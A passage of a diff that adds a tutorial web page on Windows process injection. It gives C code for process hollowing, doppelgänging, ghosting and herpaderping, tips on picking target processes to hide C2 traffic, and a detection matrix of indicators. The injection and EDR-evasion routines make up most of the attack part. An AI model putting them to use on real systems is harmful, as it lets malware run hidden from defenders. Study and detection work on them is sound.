+<span class="w">                       </span><span class="n">sections</span><span class="p">[</span><span class="n">i</span><span class="p">].</span><span class="n">SizeOfRawData</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">);</span>
+<span class="p">}</span>
+
+<span class="c1">// 6. Update PEB-&gt;ImageBaseAddress to point to our image</span>
+<span class="n">WriteProcessMemory</span><span class="p">(</span><span class="n">pi</span><span class="p">.</span><span class="n">hProcess</span><span class="p">,</span><span class="w"> </span><span class="p">(</span><span class="n">PVOID</span><span class="p">)(</span><span class="n">ctx</span><span class="p">.</span><span class="n">Rdx</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="mh">0x10</span><span class="p">),</span><span class="w"> </span><span class="o">&amp;</span><span class="n">newBase</span><span class="p">,</span><span class="w"> </span><span class="k">sizeof</span><span class="p">(</span><span class="n">PVOID</span><span class="p">),</span><span class="w"> </span><span class="nb">NULL</span><span class="p">);</span>
+
+<span class="c1">// 7. Set entry point</span>
+<span class="n">ctx</span><span class="p">.</span><span class="n">Rcx</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">(</span><span class="n">DWORD64</span><span class="p">)</span><span class="n">newBase</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">payload_entry_point_rva</span><span class="p">;</span>
+<span class="n">SetThreadContext</span><span class="p">(</span><span class="n">pi</span><span class="p">.</span><span class="n">hThread</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">ctx</span><span class="p">);</span>
+
+<span class="c1">// 8. Resume</span>
+<span class="n">ResumeThread</span><span class="p">(</span><span class="n">pi</span><span class="p">.</span><span class="n">hThread</span><span class="p">);</span>
+</code></pre></div>
+
+<p><strong>Result:</strong> Task Manager shows "svchost.exe" but it's running your code.</p>
+<p><strong>Detection:</strong></p>
+<ul>
+<li>Process created suspended then modified → strong IOC</li>
+<li>Memory image doesn't match the file on disk (EDR/forensics compare)</li>
+<li><code>NtUnmapViewOfSection</code> on the main image is very unusual</li>
+<li>Sysmon detects hollowed processes</li>
+</ul>
+<h2 id="technique-7-process-doppelganging">Technique 7: Process Doppelgänging</h2>
+<p>Uses <strong>NTFS Transactions (TxF)</strong> to create a process from a file that never actually exists on disk:</p>
+<div class="highlight"><pre><span></span><code><span class="c1">// 1. Create an NTFS transaction</span>
+<span class="n">HANDLE</span><span class="w"> </span><span class="n">hTransaction</span><span class="p">;</span>
+<span class="n">NtCreateTransaction</span><span class="p">(</span><span class="o">&amp;</span><span class="n">hTransaction</span><span class="p">,</span><span class="w"> </span><span class="n">TRANSACTION_ALL_ACCESS</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">);</span>
+
+<span class="c1">// 2. Create a transacted file (exists only within the transaction)</span>
+<span class="n">HANDLE</span><span class="w"> </span><span class="n">hTransactedFile</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">CreateFileTransacted</span><span class="p">(</span><span class="s">"C:</span><span class="se">\\</span><span class="s">Windows</span><span class="se">\\</span><span class="s">Temp</span><span class="se">\\</span><span class="s">legit.exe"</span><span class="p">,</span>
+<span class="w">    </span><span class="n">GENERIC_WRITE</span><span class="w"> </span><span class="o">|</span><span class="w"> </span><span class="n">GENERIC_READ</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="n">CREATE_ALWAYS</span><span class="p">,</span>
+<span class="w">    </span><span class="n">FILE_ATTRIBUTE_NORMAL</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="n">hTransaction</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">);</span>
+
+<span class="c1">// 3. Write your malicious PE to the transacted file</span>
+<span class="n">WriteFile</span><span class="p">(</span><span class="n">hTransactedFile</span><span class="p">,</span><span class="w"> </span><span class="n">malicious_pe</span><span class="p">,</span><span class="w"> </span><span class="n">pe_size</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">written</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">);</span>
+
+<span class="c1">// 4. Create a section from the transacted file</span>
+<span class="n">HANDLE</span><span class="w"> </span><span class="n">hSection</span><span class="p">;</span>
+<span class="n">NtCreateSection</span><span class="p">(</span><span class="o">&amp;</span><span class="n">hSection</span><span class="p">,</span><span class="w"> </span><span class="n">SECTION_ALL_ACCESS</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="n">PAGE_READONLY</span><span class="p">,</span>
+<span class="w">                </span><span class="n">SEC_IMAGE</span><span class="p">,</span><span class="w"> </span><span class="n">hTransactedFile</span><span class="p">);</span>
+
+<span class="c1">// 5. ROLLBACK the transaction - the file disappears from disk</span>
+<span class="n">NtRollbackTransaction</span><span class="p">(</span><span class="n">hTransaction</span><span class="p">,</span><span class="w"> </span><span class="n">TRUE</span><span class="p">);</span>
+<span class="c1">// The section still exists in memory even though the file is gone</span>
+
+<span class="c1">// 6. Create a process from the section</span>
+<span class="n">HANDLE</span><span class="w"> </span><span class="n">hProcess</span><span class="p">,</span><span class="w"> </span><span class="n">hThread</span><span class="p">;</span>
+<span class="n">NtCreateProcessEx</span><span class="p">(</span><span class="o">&amp;</span><span class="n">hProcess</span><span class="p">,</span><span class="w"> </span><span class="n">PROCESS_ALL_ACCESS</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="n">GetCurrentProcess</span><span class="p">(),</span>
+<span class="w">                   </span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="n">hSection</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="n">FALSE</span><span class="p">);</span>
+
+<span class="c1">// 7. Set up process parameters (command line, environment, etc.)</span>
+<span class="c1">// ... (complex - involves RtlCreateProcessParametersEx, writing to PEB)</span>
+
+<span class="c1">// 8. Create initial thread</span>
+<span class="n">NtCreateThreadEx</span><span class="p">(</span><span class="o">&amp;</span><span class="n">hThread</span><span class="p">,</span><span class="w"> </span><span class="n">THREAD_ALL_ACCESS</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="n">hProcess</span><span class="p">,</span>
+<span class="w">                  </span><span class="n">entry_point</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="n">FALSE</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">);</span>
+</code></pre></div>
+
+<p><strong>Why it's powerful:</strong> The malicious PE was written to a transacted file that was rolled back. The file never persisted on disk. But the section (memory mapping) created from it survives the rollback. EDR's minifilter may not scan a file that doesn't persist.</p>
+<p><strong>Limitations:</strong> TxF is deprecated starting Windows 10. Some AV/EDR specifically monitors TxF operations now.</p>
+<h2 id="technique-8-process-ghosting">Technique 8: Process Ghosting</h2>
+<p>Similar concept to doppelgänging, but uses file deletion timing instead of transactions:</p>
+<div class="highlight"><pre><span></span><code><span class="c1">// 1. Create a temporary file</span>
+<span class="n">HANDLE</span><span class="w"> </span><span class="n">hFile</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">CreateFile</span><span class="p">(</span><span class="s">"C:</span><span class="se">\\</span><span class="s">Temp</span><span class="se">\\</span><span class="s">ghost.exe"</span><span class="p">,</span><span class="w"> </span><span class="n">GENERIC_WRITE</span><span class="w"> </span><span class="o">|</span><span class="w"> </span><span class="n">DELETE</span><span class="p">,</span>
+<span class="w">                           </span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="n">CREATE_ALWAYS</span><span class="p">,</span><span class="w"> </span><span class="n">FILE_ATTRIBUTE_NORMAL</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">);</span>
+
+<span class="c1">// 2. Mark it for deletion (FILE_DISPOSITION_INFORMATION)</span>
+<span class="n">FILE_DISPOSITION_INFO</span><span class="w"> </span><span class="n">info</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">{</span><span class="w"> </span><span class="n">TRUE</span><span class="w"> </span><span class="p">};</span>
+<span class="n">SetFileInformationByHandle</span><span class="p">(</span><span class="n">hFile</span><span class="p">,</span><span class="w"> </span><span class="n">FileDispositionInfo</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">info</span><span class="p">,</span><span class="w"> </span><span class="k">sizeof</span><span class="p">(</span><span class="n">info</span><span class="p">));</span>
+<span class="c1">// File is now "delete-pending" - will be deleted when handle closes</span>
+<span class="c1">// But it's still open and accessible through our handle</span>
+
+<span class="c1">// 3. Write the malicious PE</span>
+<span class="n">WriteFile</span><span class="p">(</span><span class="n">hFile</span><span class="p">,</span><span class="w"> </span><span class="n">malicious_pe</span><span class="p">,</span><span class="w"> </span><span class="n">pe_size</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">written</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">);</span>
+
+<span class="c1">// 4. Create a section from the delete-pending file</span>
+<span class="n">HANDLE</span><span class="w"> </span><span class="n">hSection</span><span class="p">;</span>
+<span class="n">NtCreateSection</span><span class="p">(</span><span class="o">&amp;</span><span class="n">hSection</span><span class="p">,</span><span class="w"> </span><span class="n">SECTION_ALL_ACCESS</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span>
+<span class="w">                </span><span class="n">PAGE_READONLY</span><span class="p">,</span><span class="w"> </span><span class="n">SEC_IMAGE</span><span class="p">,</span><span class="w"> </span><span class="n">hFile</span><span class="p">);</span>
+
+<span class="c1">// 5. Close the file handle - file is deleted from disk</span>
+<span class="n">CloseHandle</span><span class="p">(</span><span class="n">hFile</span><span class="p">);</span>
+<span class="c1">// The section survives - the process image is in memory</span>
+
+<span class="c1">// 6. Create process from section (same as doppelgänging)</span>
+<span class="n">NtCreateProcessEx</span><span class="p">(</span><span class="o">&amp;</span><span class="n">hProcess</span><span class="p">,</span><span class="w"> </span><span class="p">...);</span>
+</code></pre></div>
+
+<p><strong>Key insight:</strong> A file marked for deletion is in a special state - it exists (open handle), but AV might not be able to scan it because new opens are blocked. The section persists after the file is deleted.</p>
+<h2 id="technique-9-process-herpaderping">Technique 9: Process Herpaderping</h2>
+<p>Modify the file on disk <strong>after</strong> the section is created but <strong>before</strong> the kernel finishes scanning:</p>
+<div class="highlight"><pre><span></span><code><span class="c1">// 1. Create a file and write malicious PE</span>
+<span class="n">HANDLE</span><span class="w"> </span><span class="n">hFile</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">CreateFile</span><span class="p">(</span><span class="s">"C:</span><span class="se">\\</span><span class="s">Temp</span><span class="se">\\</span><span class="s">legit.exe"</span><span class="p">,</span><span class="w"> </span><span class="n">GENERIC_READ</span><span class="w"> </span><span class="o">|</span><span class="w"> </span><span class="n">GENERIC_WRITE</span><span class="p">,</span>
+<span class="w">                           </span><span class="n">FILE_SHARE_READ</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="n">CREATE_ALWAYS</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">);</span>
+<span class="n">WriteFile</span><span class="p">(</span><span class="n">hFile</span><span class="p">,</span><span class="w"> </span><span class="n">malicious_pe</span><span class="p">,</span><span class="w"> </span><span class="n">pe_size</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">written</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">);</span>
+
+<span class="c1">// 2. Create a section from the malicious file</span>
+<span class="n">HANDLE</span><span class="w"> </span><span class="n">hSection</span><span class="p">;</span>
+<span class="n">NtCreateSection</span><span class="p">(</span><span class="o">&amp;</span><span class="n">hSection</span><span class="p">,</span><span class="w"> </span><span class="n">SECTION_ALL_ACCESS</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span>
+<span class="w">                </span><span class="n">PAGE_READONLY</span><span class="p">,</span><span class="w"> </span><span class="n">SEC_IMAGE</span><span class="p">,</span><span class="w"> </span><span class="n">hFile</span><span class="p">);</span>
+<span class="c1">// The section has the MALICIOUS content locked in</span>
+
+<span class="c1">// 3. NOW overwrite the file with a LEGITIMATE PE</span>
+<span class="n">SetFilePointer</span><span class="p">(</span><span class="n">hFile</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="n">FILE_BEGIN</span><span class="p">);</span>
+<span class="n">WriteFile</span><span class="p">(</span><span class="n">hFile</span><span class="p">,</span><span class="w"> </span><span class="n">legitimate_pe</span><span class="p">,</span><span class="w"> </span><span class="n">legit_size</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">written</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">);</span>
+<span class="c1">// The file on disk now looks clean</span>
+
+<span class="c1">// 4. Create the process from the section</span>
+<span class="n">NtCreateProcessEx</span><span class="p">(</span><span class="o">&amp;</span><span class="n">hProcess</span><span class="p">,</span><span class="w"> </span><span class="p">...);</span>
+
+<span class="c1">// 5. When EDR checks the file on disk - it sees the legitimate PE</span>
+<span class="c1">//    But the process is actually running the malicious PE from the section</span>
+</code></pre></div>
+
+<p><strong>Why it works:</strong> <code>NtCreateSection</code> reads the file content into the section at creation time. Subsequent changes to the file don't affect the section. EDR may scan the file after the section is created, seeing the clean version, while the process runs the malicious one.</p>
+<h2 id="choosing-an-injection-target">Choosing an Injection Target</h2>
+<p>Not all processes are equal targets:</p>
+<div class="highlight"><pre><span></span><code>Good targets (blend in):
+  explorer.exe    - always running, does lots of things, good cover
+  svchost.exe     - many instances, hard to distinguish suspicious activity
+  RuntimeBroker.exe - common background process
+  dllhost.exe     - COM surrogate, runs frequently
+  taskhostw.exe   - task scheduler host
+
+Bad targets (stand out):
+  notepad.exe     - simple app, shouldn't make network connections
+  calc.exe        - same issue
+  lsass.exe       - protected, object callbacks block access
+  csrss.exe       - PPL protected
+  services.exe    - critical, monitored closely
+</code></pre></div>
+
+<p><strong>Process selection criteria:</strong></p>
+<ul>
+<li>Already running (don't create new processes)</li>
+<li>Makes network connections normally (for C2 callbacks)</li>
+<li>Runs at the right integrity level</li>
+<li>Has the right access to resources you need</li>
+<li>Not protected (PPL/PPL-AntiMalware)</li>
+</ul>
+<h2 id="detection-matrix">Detection Matrix</h2>
+<table>
+<thead>
+<tr>
+<th>Technique</th>
+<th>APIs Used</th>
+<th>Key IOC</th>
+<th>Stealth</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Remote Thread</td>
+<td>OpenProcess, VirtualAllocEx, WriteProcessMemory, CreateRemoteThread</td>
+<td>Remote thread creation (Sysmon 8)</td>
+<td>Low</td>
+</tr>
+<tr>
+<td>APC Injection</td>
+<td>OpenProcess, VirtualAllocEx, WriteProcessMemory, QueueUserAPC</td>
+<td>APC to foreign process</td>
+<td>Medium</td>
+</tr>
+<tr>
+<td>Early Bird</td>
+<td>CreateProcess(SUSPENDED), VirtualAllocEx, WriteProcessMemory, QueueUserAPC</td>
+<td>Suspended process + APC</td>
+<td>Medium</td>
+</tr>
+<tr>
+<td>Thread Hijacking</td>
+<td>OpenThread, SuspendThread, SetThreadContext, ResumeThread</td>
+<td>Context modification</td>
+<td>Medium-High</td>
+</tr>
+<tr>
+<td>Section Injection</td>
+<td>NtCreateSection, NtMapViewOfSection</td>
+<td>No WriteProcessMemory</td>
+<td>High</td>
+</tr>
+<tr>
+<td>Process Hollowing</td>
+<td>CreateProcess(SUSPENDED), NtUnmapViewOfSection, WriteProcessMemory</td>
+<td>Image unmapped + rewritten</td>
+<td>Medium</td>
+</tr>
+<tr>
+<td>Doppelgänging</td>
+<td>TxF + NtCreateSection + NtCreateProcessEx</td>
+<td>Transacted file operations</td>
+<td>High</td>
+</tr>
+<tr>
+<td>Ghosting</td>
+<td>Delete-pending file + NtCreateSection</td>
+<td>File gone before scan</td>
+<td>High</td>
+</tr>
+<tr>
+<td>Herpaderping</td>
+<td>NtCreateSection + overwrite file</td>
+<td>File/section mismatch</td>
+<td>High</td>
+</tr>
+</tbody>
+</table>
+<hr />
+<h2 id="key-takeaways">Key Takeaways</h2>
+<ol>
+<li>Classic remote thread injection uses four monitored APIs - it's a baseline to understand, not a production technique</li>
+<li>APC injection avoids thread creation but requires an alertable target thread</li>
+<li>Early Bird exploits the race between process creation and EDR hook installation</li>
+<li>Thread hijacking is stealthier (no new thread/APC) but risks crashing the target</li>
+<li>Section injection via <code>NtMapViewOfSection</code> eliminates <code>WriteProcessMemory</code> from the call sequence</li>
+<li>Process hollowing replaces an entire process image - detected by memory/disk comparison</li>
+<li>Doppelgänging, ghosting, and herpaderping abuse file system timing to evade on-disk scanning</li>
+<li>Target process selection matters as much as the injection technique itself</li>
+</ol>
+  </article>
+  <nav class="pager"><a class="prev" href="11-shellcode-and-loaders.html"><span class="dir">&#8592; Previous</span><span class="ttl">Shellcode &amp; Loaders</span></a><a class="next" href="13-module-stomping.html"><span class="dir">Next &#8594;</span><span class="ttl">Module Stomping &amp; DLL Hollowing</span></a></nav>
+</main>
+<aside class="rail-right"><div class="label">On this page</div><nav><a href="#why-inject" class="h2">Why Inject?</a>
+<a href="#technique-1-classic-remote-thread-injection" class="h2">Technique 1: Classic Remote Thread Injection</a>
+<a href="#technique-2-apc-injection" class="h2">Technique 2: APC Injection</a>
+<a href="#technique-3-early-bird-injection" class="h2">Technique 3: Early Bird Injection</a>
+<a href="#technique-4-thread-hijacking" class="h2">Technique 4: Thread Hijacking</a>
+<a href="#technique-5-ntmapviewofsection-section-injection" class="h2">Technique 5: NtMapViewOfSection (Section Injection)</a>
+<a href="#technique-6-process-hollowing" class="h2">Technique 6: Process Hollowing</a>
+<a href="#technique-7-process-doppelganging" class="h2">Technique 7: Process Doppelgänging</a>
+<a href="#technique-8-process-ghosting" class="h2">Technique 8: Process Ghosting</a>
+<a href="#technique-9-process-herpaderping" class="h2">Technique 9: Process Herpaderping</a>
+<a href="#choosing-an-injection-target" class="h2">Choosing an Injection Target</a>
+<a href="#detection-matrix" class="h2">Detection Matrix</a>
+<a href="#key-takeaways" class="h2">Key Takeaways</a></nav></aside>
+</div>
+<footer class="foot">
+  <span>&copy; 2026 Malek Abbes</span>
+  <span class="disclaimer">For authorised testing, lab study, and CTFs only. Run these techniques
+  only against systems you own or have written permission to test.</span>
+  <span><a href="https://github.com/xMalekk/windows-internals">Source on GitHub</a> &middot; <a href="https://xmalekk.github.io/">malekabbes.dev</a></span>
+</footer>
+<script>
+(function(){
+  var bar=document.getElementById('progress');
+  var main=document.getElementById('main');
+  function onScroll(){
+    if(bar){var h=document.documentElement;
+      var sc=h.scrollTop||document.body.scrollTop;
+      var max=(h.scrollHeight-h.clientHeight)||1;
+      bar.style.width=(sc/max*100)+'%';}
+  }
+  window.addEventListener('scroll',onScroll,{passive:true});onScroll();
+  // scrollspy for right rail + left rail
+  var links=[].slice.call(document.querySelectorAll('.rail-right nav a'));
+  var heads=links.map(function(a){return document.getElementById(a.getAttribute('href').slice(1));}).filter(Boolean);
+  if(heads.length){
+    var obs=new IntersectionObserver(function(es){
+      es.forEach(function(e){
+        if(e.isIntersecting){
+          links.forEach(function(l){l.classList.remove('active');});
+          var m=document.querySelector('.rail-right nav a[href="#'+e.target.id+'"]');
+          if(m)m.classList.add('active');
+        }});
+    },{rootMargin:'-10% 0px -75% 0px'});
+    heads.forEach(function(h){obs.observe(h);});
+  }
+})();
+</script>
+</body></html>
